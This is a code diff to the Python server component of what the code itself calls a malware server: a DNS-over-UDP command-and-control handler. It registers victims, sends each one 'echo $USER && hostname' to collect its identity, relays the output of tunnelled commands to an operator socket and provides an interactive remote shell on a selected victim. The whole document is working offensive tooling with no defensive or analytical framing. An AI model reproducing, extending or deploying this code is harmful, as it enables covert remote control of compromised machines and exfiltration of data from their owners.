@@ -23,17 +23,27 @@ class QueriesManager:
         logging.info(
             f"Sarting malware server on {listening_host} {listening_port} (UDP)."
         )
-        self.s = socket(AF_INET, SOCK_DGRAM)
-        self.s.bind((listening_host, listening_port))
-        while True:
-            data, (host, port) = self.s.recvfrom(QueriesManager.max_paquet_size)
-            dnsquery = DNSQuery(data)
-            if dnsquery.isHelloQuery():
-                self.victims[host] = Victim(host, port)
-            if self.current_victim and host == self.current_victim.ip_adress:
-                self.hacker_socket.send(dnsquery.extractPayload().encode())
-            response = self.victims[host].getResponse(dnsquery)
-            self.s.sendto(response, (host, port))
+        try:
+            self.s = socket(AF_INET, SOCK_DGRAM)
+            self.s.bind((listening_host, listening_port))
+            while True:
+                data, (host, port) = self.s.recvfrom(QueriesManager.max_paquet_size)
+                dnsquery = DNSQuery(data)
+                if dnsquery.isHelloQuery():
+                    self.victims[host] = Victim(host, port)
+                    self.s.sendto(dnsquery.generateResponse("echo $USER && hostname".encode()), (self.victims[host].ip_adress, self.victims[host].port))
+                elif not self.victims[host].hostname or not self.victims[host].username:
+                    data = dnsquery.extractPayload().strip().split('\n')
+                    assert len(data) == 2
+                    self.victims[host].username = data[0]
+                    self.victims[host].hostname = data[1]
+                elif self.current_victim and host == self.current_victim.ip_adress:
+                    self.hacker_socket.send(dnsquery.extractPayload().encode())
+                    self.printShell()
+                self.victims[host].setCurrentQuery(dnsquery)
+        except BrokenPipeError:
+            self.s.close()
+            raise ValueError("Server stop due to unexpected closed connection !")
 
     def close(self) -> None:
         self.s.close()
@@ -41,7 +51,7 @@ class QueriesManager:
     def listVictims(self) -> str:
         return "/n".join(
             map(
-                lambda vic: f"IP: {vic.ip_adress}, Port: {vic.port}, Username: {vic.username}, Hostname: {vic.hostname}",
+                lambda vic: f"IP: {vic.ip_adress}, Port: {vic.port}, Username: {vic.username}, Hostname: {vic.hostname}\n",
                 self.victims.values(),
             )
         )
@@ -53,8 +63,18 @@ class QueriesManager:
         self.hacker_socket.send(f"You are now connected to the victim:\n".encode())
         self.hacker_socket.send(f"IP: {self.current_victim.ip_adress}, Port: {self.current_victim.port}, Username: {self.current_victim.username}, Hostname: {self.current_victim.hostname}\n".encode())
         self.hacker_socket.send(f"You can close the shell with the command:\n    closeshell\n".encode())
+        self.hacker_socket.send(f"You must use closeshell and not CTR+C (or CTRL+Z or CTRL+D). That will lead to a crash of the server due to unexpected closed connection.\n".encode())
+        self.printShell()
         
     def closeAdminInterfaceConnection(self,) -> None:
         self.current_victim = None
-        self.hacker_socket.send(f"You are now disconnected to the victim.\n".encode())
         self.hacker_socket = None
+        
+    def respond(self, command: bytes) -> None:
+        assert self.current_victim
+        response = self.current_victim.generateResponse(command)
+        self.s.sendto(response, (self.current_victim.ip_adress, self.current_victim.port))
+        
+    def printShell(self) -> None:
+        assert self.current_victim
+        self.hacker_socket.send((self.current_victim.username + "@" + self.current_victim.hostname + "> ").encode())
